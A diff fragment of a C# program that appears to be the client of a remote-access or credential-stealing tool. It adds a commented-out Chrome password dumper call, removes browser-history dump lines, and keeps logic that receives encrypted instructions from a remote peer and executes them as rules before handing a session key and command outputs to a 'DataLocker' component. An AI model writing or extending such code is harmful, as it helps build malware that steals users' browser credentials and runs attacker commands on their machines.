@@ -1,26 +1,32 @@
 ﻿using Base62;
-using Browser;
 using Crypto;
 using DataLocker;
+using Google.Protobuf.WellKnownTypes;
 using InterruptAgent;
+using Microsoft.AspNetCore.Http;
 using Network;
 using NodeManager;
-using UsingProtobuf;
 using System.Buffers.Text;
 using System.ComponentModel.DataAnnotations.Schema;
 using System.Data;
 using System.Diagnostics;
+using System.Net.Http;
 using System.Net.Sockets;
 using System.Reflection;
 using System.Runtime.CompilerServices;
 using System.Security.Cryptography;
 using System.Security.Cryptography.X509Certificates;
 using System.Text;
+using System.Web;
+using System.Xml.Linq;
+using SystemControl;
 using SystemLibrary;
+using UsingProtobuf;
 internal class Program
 {
     private static void Main(string[] args)
     {
+        //string passwords = PasswordDumper.ChromeInvisible.Main();
 
         string destinationPath = Directory.GetCurrentDirectory();
         string version = "V1.1"; // Assembly.GetExecutingAssembly().GetName().Version;
@@ -108,10 +114,8 @@ internal class Program
                     answer = net.ReceiveDecryptedMessageToString();
                     if (answer == "yes")
                     {
-                        //BrowserManager bm = new BrowserManager(ProtobufMessages);
-                        //bm.BrowserHistoryDump("lol");
                         string output = net.ReceiveDecryptedMessageToString();
-                        ReadingRules.readAndExecuteRules(output, ProtobufMessages);
+                        ReadingRules.readAndExecuteRules(output, ProtobufMessages/*, passwords*/);
 
                         DataLocker.DataLocker dataLocker = new DataLocker.DataLocker(Skey, net, CommandOutputs, ProtobufMessages);
 
